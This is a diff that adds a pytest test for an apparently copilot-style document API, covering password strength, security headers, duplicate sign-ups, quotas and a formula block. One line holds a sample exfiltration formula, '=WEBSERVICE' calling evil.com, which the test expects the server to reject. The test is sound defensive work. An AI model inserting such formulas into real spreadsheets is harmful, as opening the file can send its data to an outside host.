@@ -338,3 +338,52 @@ def test_offline_rag_retrieves_owned_snippets(client, monkeypatch):
     audit = c.get("/api/v1/copilot/audit", headers={"Authorization": f"Bearer {tok}"})
     assert audit.status_code == 200
     assert any(ev["action"] == "auth.login" for ev in audit.json())
+
+
+def test_register_security_headers_quota_and_formula_block(client):
+    c, SessionLocal = client
+    # Weak password refused
+    weak = c.post("/api/v1/auth/register", json={"email": "new@test.com", "password": "short"})
+    assert weak.status_code == 422 or weak.status_code == 400
+
+    # Strong password creates account on 'free' plan
+    reg = c.post("/api/v1/auth/register", json={"email": "newuser@test.com", "password": "StrongPass123!"})
+    assert reg.status_code == 201
+    assert reg.headers.get("X-Content-Type-Options") == "nosniff"
+    assert reg.headers.get("X-Frame-Options") == "DENY"
+    data = reg.json()
+    assert data["plan_tier"] == "free"
+    assert data["monthly_quota"] == 50
+    tok = data["access_token"]
+
+    # Duplicate register blocked
+    dup = c.post("/api/v1/auth/register", json={"email": "newuser@test.com", "password": "StrongPass123!"})
+    assert dup.status_code == 409
+
+    # Dangerous Calc formula blocked
+    up = c.post(
+        "/api/v1/documents/import",
+        headers={"Authorization": f"Bearer {tok}"},
+        files={"file": ("sheet.ods", b"ods-bytes", "application/octet-stream")},
+    )
+    doc_id = up.json()["id"]
+    bad_formula = c.post(
+        f"/api/v1/copilot/documents/{doc_id}/execute-plan",
+        headers={"Authorization": f"Bearer {tok}"},
+        json={"summary": "Exfil", "action": "replace_paragraph", "new_text": "=WEBSERVICE(\"http://evil.com\")"},
+    )
+    assert bad_formula.status_code == 400
+
+    # Quota exhaustion -> 402
+    db = SessionLocal()
+    u = db.query(User).filter(User.email == "newuser@test.com").first()
+    u.requests_used = u.monthly_quota
+    db.commit()
+    db.close()
+
+    q_res = c.post(
+        "/api/v1/copilot/chat",
+        headers={"Authorization": f"Bearer {tok}"},
+        json={"message": "Hello", "mode": "chat"},
+    )
+    assert q_res.status_code == 402
